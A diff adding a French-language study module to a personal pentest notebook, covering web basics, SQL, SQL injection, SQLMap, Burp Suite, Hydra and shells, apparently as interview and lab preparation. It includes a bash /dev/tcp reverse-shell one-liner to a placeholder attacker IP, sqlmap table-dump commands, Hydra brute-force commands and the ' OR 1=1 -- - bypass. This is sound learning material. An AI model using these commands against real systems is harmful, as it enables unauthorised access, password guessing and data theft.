@@ -1832,6 +1832,190 @@ search -f flag*.txt
 
 ---
 
+### Web : applications, bases de données et outils offensifs (module 8)
+
+> Le module central pour ta cible AppSec / sécurité IA. Tout ce qui suit sert en entretien : sache l'expliquer avec tes mots ET montrer la commande.
+
+#### Comment marche une application web (Web Application Basics)
+
+**Le modèle client-serveur :** ton navigateur (le **client**) envoie une **requête HTTP**, le **serveur** renvoie une **réponse HTTP** (la page, des données). HTTP en clair, **HTTPS** chiffré par TLS.
+
+| Côté | Où ça tourne | Technologies | Sécurité |
+|---|---|---|---|
+| **Client (front-end)** | Dans le navigateur | HTML (structure), CSS (style), **JavaScript** (comportement) | Les contrôles ici sont **cosmétiques**, tout se contourne |
+| **Serveur (back-end)** | Sur le serveur distant | PHP, Python, Node, **SQL** | C'est ICI que la vraie validation doit se faire |
+
+> **La règle d'or de l'AppSec (à sortir en entretien) :** *"Never trust the client."* Tout ce qui vient du navigateur (champs, cookies, paramètres d'URL, en-têtes) peut être modifié par l'utilisateur. Un filtre en JavaScript n'est pas une protection, c'est une suggestion.
+
+**Les briques d'une page :** **HTML** = la structure (le squelette, ex : `<form action="/login" method="POST">`), **CSS** = l'apparence (la peinture), **JavaScript** = le comportement, exécuté dans le navigateur.
+
+**Méthodes HTTP :** `GET` (lire, paramètres dans l'URL), `POST` (envoyer des données dans le corps), `PUT` (mettre à jour), `DELETE` (supprimer).
+
+**Codes de statut à connaître :** `200` OK, `301/302` redirection, `403` interdit, `404` introuvable, `500` erreur serveur.
+
+**Cookies et sessions :** HTTP est "sans mémoire". Pour te reconnaître d'une page à l'autre, le serveur te donne un **cookie de session** (ex : `PHPSESSID`). Voler ce cookie = usurper la session (*session hijacking*).
+
+**Les DevTools (F12), ton premier outil :** l'**Inspecteur/DOM** (lire et modifier la page en direct), l'onglet **Network** (voir les requêtes/réponses), l'onglet **Application/Storage** (cookies, `localStorage`, `sessionStorage`). Réflexe : chercher des infos sensibles laissées dans le code source, les commentaires HTML ou le `localStorage`.
+
+#### JavaScript Essentials
+
+- **Requêtes asynchrones :** `fetch()` et `XMLHttpRequest` permettent au JS d'appeler le serveur sans recharger la page. C'est ce qui alimente les **API**.
+- **Stockage navigateur :** `localStorage` (persistant) et `sessionStorage` (le temps de l'onglet). On y trouve souvent des **tokens** mal protégés.
+- **JWT (JSON Web Token) :** un jeton d'authentification en 3 parties séparées par des points (`header.payload.signature`), encodées en base64. Le payload est **lisible par tous** (base64, pas chiffré). Se décode d'un coup d'œil sur jwt.io.
+
+**Contournement d'un filtre côté client (technique clé) :**
+1. Le formulaire bloque certains caractères via un script JS **local**
+2. Remplis-le avec des données **valides** pour passer le filtre JS
+3. **Intercepte** la requête avec Burp avant qu'elle parte
+4. **Modifie** la valeur interceptée pour injecter ton payload
+5. `Forward` : le serveur reçoit le payload, le filtre a été zappé
+
+#### SQL Fundamentals (bases de données)
+
+**Vocabulaire :** une **base de données** contient des **tables** (comme des feuilles Excel), chaque table a des **colonnes** (champs) et des **lignes** (enregistrements). **MySQL** est le SGBD le plus courant en labo.
+
+**Casse :** les **mots-clés** SQL sont insensibles à la casse (`SELECT` = `select`), on les met en MAJUSCULES par convention. Les noms de tables peuvent être sensibles à la casse selon l'OS.
+
+**Les 4 opérations CRUD (par cœur) :**
+
+| Opération | Mot-clé | Exemple |
+|---|---|---|
+| **C**reate | `INSERT INTO` | `INSERT INTO users (name, pass) VALUES ('bob', '1234');` |
+| **R**ead | `SELECT` | `SELECT * FROM users;` (tout) ; `SELECT name FROM users;` (une colonne) |
+| **U**pdate | `UPDATE ... SET ... WHERE` | `UPDATE users SET pass = 'new' WHERE id = 1;` |
+| **D**elete | `DELETE FROM ... WHERE` | `DELETE FROM users WHERE id = 1;` |
+
+> **DANGER (vécu) :** oublier la clause `WHERE` dans un `UPDATE` ou un `DELETE` applique le changement à **TOUTES les lignes**. `DELETE FROM users;` vide la table entière.
+
+**Filtrer et trier :** `WHERE` (condition), `ORDER BY colonne DESC` (trier), `LIMIT 1` (limiter), `LIKE '%mot%'` (recherche partielle).
+
+**Fonctions utiles (vues en labo) :**
+
+| Fonction | Rôle |
+|---|---|
+| `COUNT()` | Compter les lignes (`SELECT COUNT(DISTINCT category) FROM tools;`) |
+| `CONCAT(a,b)` | Coller des chaînes |
+| `GROUP_CONCAT(col SEPARATOR ' & ')` | Regrouper plusieurs lignes en une seule |
+| `LENGTH(champ)` | Nombre de caractères |
+| `SUBSTRING(champ, début, long)` | Extraire un morceau de texte |
+| `SUM()` / `MAX()` / `MIN()` | Somme / maximum / minimum |
+| `DISTINCT` | Éliminer les doublons |
+
+**Erreurs et pièges rencontrés :**
+- `ERROR 1062 (23000): Duplicate entry` : tu insères un `id` déjà pris (violation de clé primaire). Change l'id.
+- **Piège de l'invite `'>` ou `">`** : tu as oublié de fermer un guillemet, MySQL attend la suite. Solution : `Ctrl + C` pour annuler, ou taper le guillemet manquant puis `\c`.
+
+#### Injection SQL (SQLi) — le côté offensif
+
+**Le principe :** quand une appli insère ta saisie **directement** dans une requête SQL sans la nettoyer, tu peux **casser la requête** et en injecter une autre.
+
+**Contournement d'authentification, l'exemple culte :**
+```
+' OR 1=1 -- -
+```
+Si le login exécute `SELECT * FROM users WHERE user='SAISIE' AND pass='...'`, ta saisie transforme la requête en `... WHERE user='' OR 1=1 -- -'`. `1=1` est **toujours vrai** et `-- -` **commente** le reste (le contrôle du mot de passe saute). Tu es connecté sans mot de passe.
+
+- **Caractères de commentaire :** `-- -` et `#` annulent la fin de la requête
+- **UNION-based :** `UNION SELECT` pour aspirer des données d'autres tables
+- **Défense (entretien) :** les **requêtes préparées** (prepared statements / requêtes paramétrées). La donnée n'est jamais mélangée au code SQL. C'est LA réponse à donner.
+
+#### SQLMap (injection SQL automatisée)
+
+Détecte et exploite les injections SQL automatiquement.
+```
+sqlmap -u "http://CIBLE/page.php?id=1" --batch --dbs            # lister les bases
+sqlmap -u "http://CIBLE/page.php?id=1" -D nom_base --tables     # lister les tables
+sqlmap -u "http://CIBLE/page.php?id=1" -D nom_base -T users --dump  # extraire (dump)
+sqlmap -r request.txt -p username --batch --dump               # depuis une requête Burp (POST/session)
+```
+- `-u` l'URL avec le paramètre à tester ; `--batch` accepte les choix par défaut ; `-r request.txt` rejoue une requête sauvegardée depuis Burp (indispensable pour le POST et les sessions authentifiées) ; `-p` le paramètre précis ; `-D`/`-T` la base/la table ciblée.
+
+#### Web Services et API (Web Service Basics)
+
+- **API (Application Programming Interface) :** une porte d'entrée qui permet à des programmes de se parler. Une appli web moderne = un front-end qui appelle des **API** en arrière-plan.
+- **REST :** le style d'API le plus courant. On agit sur des **ressources** via les méthodes HTTP, les données transitent souvent en **JSON**.
+- **Endpoint :** une URL précise de l'API (ex : `/api/users/1`).
+- **SOAP :** un ancien style d'API, en XML, plus lourd.
+
+> **En cyber (et pour ton cap IA) :** les applications d'IA exposent leurs modèles via des **API**. Savoir les tester (authentification, autorisations, injection) est exactement le cœur de l'AppSec IA.
+
+#### Burp Suite (le proxy d'interception)
+
+**Ce que c'est :** un **proxy** qui se place entre ton navigateur et le serveur. Il **intercepte**, lit et **modifie** chaque requête. L'outil n°1 du test d'applis web.
+
+**Éditions :** **Community** (gratuite, test manuel), **Professional** (scanner auto + Intruder complet), **Enterprise** (scans serveur automatisés).
+
+**Les modules à connaître :**
+
+| Module | Rôle |
+|---|---|
+| **Proxy** | Le cœur : intercepter et modifier le trafic |
+| **Repeater** | Renvoyer une même requête modifiée, encore et encore, pour tester |
+| **Intruder** | Attaque automatisée (brute-force, fuzzing de paramètres) |
+| **Target / Scope** | L'arborescence du site + le périmètre autorisé du test |
+| **Decoder / Comparer** | Encoder/décoder (base64, URL) et comparer deux réponses |
+
+**Mise en place (les galères classiques) :**
+1. **Rediriger le trafic :** l'extension **FoxyProxy** dans le navigateur, pointée sur `127.0.0.1:8080`.
+2. **Certificat pour le HTTPS :** sinon erreurs TLS. Aller sur `http://burp/cert`, télécharger `cacert.der`, l'importer dans Firefox (Préférences → Certificats) et cocher "Faire confiance à cette CA".
+3. **Scope :** ajouter la cible dans Target → Add to Scope pour ne pas noyer Burp dans le trafic parasite.
+
+**Le flux type :** `Intercept ON` → action dans le navigateur → la requête est capturée → tu la modifies → `Forward`, ou envoi vers **Repeater** (`Ctrl+R`) pour jouer avec.
+
+#### Hydra (brute-force d'authentification)
+
+Teste des milliers de mots de passe contre un service de login.
+```
+hydra -l admin -P /usr/share/wordlists/rockyou.txt CIBLE ssh -t 4    # SSH
+hydra -L users.txt -P rockyou.txt CIBLE ftp                          # FTP
+```
+- `-l` un seul login / `-L` une liste ; `-p` un seul mot de passe / `-P` une liste ; `-t 4` nombre de tâches parallèles.
+
+**Formulaire web (le plus dur), format `chemin:corps:échec` :**
+```
+hydra -l admin -P rockyou.txt CIBLE http-post-form "/login.php:user=^USER^&pass=^PASS^:F=Invalid" -vV
+```
+
+**Tableau de déblocage Hydra (tes vraies galères) :**
+
+| Blocage | Cause | Solution |
+|---|---|---|
+| Tout réussit d'un coup (faux positifs) | La chaîne d'échec `F=` est absente ou fausse | Copier le message EXACT affiché après un mauvais login dans `F=` |
+| Variables non remplacées | Mauvais délimiteurs | Utiliser `^USER^` et `^PASS^` en MAJUSCULES |
+| Session / CSRF | Le formulaire exige un cookie ou un token | Ajouter `:H=Cookie: PHPSESSID=xyz` |
+| Le shell casse la commande | `&` interprété par le terminal | Entourer tout le bloc du formulaire de `"..."` |
+| Blocage d'IP (rate-limiting) | Trop de threads | Réduire : `-t 1` |
+
+#### Shells : reverse, bind et stabilisation TTY
+
+**La différence (question d'entretien classique) :**
+- **Reverse shell :** la **cible se connecte à TOI**. Tu écoutes, elle vient. Passe les pare-feu car c'est du trafic **sortant**. Le plus courant.
+- **Bind shell :** la **cible ouvre un port** et t'attend, tu t'y connectes. Souvent bloqué par les pare-feu entrants.
+
+```
+# Sur TA machine : l'écouteur
+nc -lvnp 4444
+
+# Sur la CIBLE : reverse shell bash
+bash -i >& /dev/tcp/TON_IP/4444 0>&1
+```
+
+**Stabiliser un shell (indispensable : un shell nc brut n'a ni flèches ni Ctrl+C sûr) :**
+```
+# 1. Obtenir un vrai terminal (PTY) via Python
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+# 2. Ctrl+Z pour suspendre
+# 3. Configurer le terminal local et revenir au shell
+stty raw -echo; fg
+# 4. Réparer l'affichage
+export TERM=xterm
+```
+> **Pourquoi c'est vital :** sans stabilisation, un `Ctrl+C` malheureux **tue ta connexion** et tu perds l'accès. Avec, tu retrouves un vrai shell (historique, flèches, tab).
+
+> **Rappel Gobuster** (déjà détaillé plus haut) : `gobuster dir` pour les répertoires cachés, `gobuster vhost` pour les sous-domaines virtuels. Options vues en Web : `-x php,html,txt` (extensions), `-b 404,403` (masquer ces codes), `-r` (suivre les redirections).
+
+---
+
 ## 4. Glossaire (concepts & définitions)
 
 > Mes définitions, avec mes mots.
@@ -1929,6 +2113,23 @@ search -f flag*.txt
 - **migrate** : commande Meterpreter qui déplace l'agent dans un autre processus, pour stabiliser la session et garder les privilèges.
 - **NTHash** : la vraie empreinte du mot de passe Windows (la 2e moitié d'une ligne hashdump). Se casse avec John au format `NT`.
 - **Loot / Looting** : la phase de pillage après compromission (documents, mots de passe, clés) dans `C:\Users\<user>\Documents`, Desktop, Downloads.
+- **Client-side / Server-side** : côté navigateur (contrôles cosmétiques, contournables) vs côté serveur (la vraie sécurité). "Never trust the client."
+- **HTTP / HTTPS** : le protocole du web (requête/réponse). HTTPS = HTTP chiffré par TLS.
+- **Cookie de session** : petit jeton (ex : `PHPSESSID`) qui permet au serveur de te reconnaître. Le voler = usurper la session.
+- **DevTools (F12)** : outils du navigateur pour inspecter le DOM, les requêtes réseau et le stockage (cookies, localStorage).
+- **JWT (JSON Web Token)** : jeton d'auth en 3 parties base64 (`header.payload.signature`). Le payload est lisible par tous.
+- **API** : interface qui permet à des programmes de se parler. **REST** = style d'API sur HTTP + JSON. **Endpoint** = une URL d'API.
+- **CRUD** : les 4 opérations sur une base de données : Create (INSERT), Read (SELECT), Update, Delete.
+- **SQLi (injection SQL)** : injecter du SQL via une saisie non filtrée. Exemple culte : `' OR 1=1 -- -`. Défense : requêtes préparées.
+- **SQLMap** : outil qui détecte et exploite les injections SQL automatiquement.
+- **Burp Suite** : proxy d'interception, l'outil n°1 du test d'applis web (Proxy, Repeater, Intruder).
+- **Proxy** : intermédiaire qui voit et modifie le trafic entre le navigateur et le serveur.
+- **Payload** : la charge utile, le morceau de code/donnée malveillant qu'on injecte.
+- **Fuzzing** : envoyer des milliers d'entrées variées pour trouver une faille ou un comportement anormal.
+- **Hydra** : outil de brute-force d'authentification (SSH, FTP, formulaires web).
+- **Reverse shell** : la cible se connecte à l'attaquant (passe les pare-feu sortants). **Bind shell** : la cible ouvre un port, l'attaquant s'y connecte.
+- **Stabilisation TTY** : transformer un shell instable (nc) en vrai terminal interactif (`python3 -c 'import pty...'`, `stty raw -echo`).
+- **AppSec (sécurité applicative)** : sécuriser les applications web/API contre les failles logicielles (injection, auth, autorisations). Le cœur de ton cap.
 
 ---
 
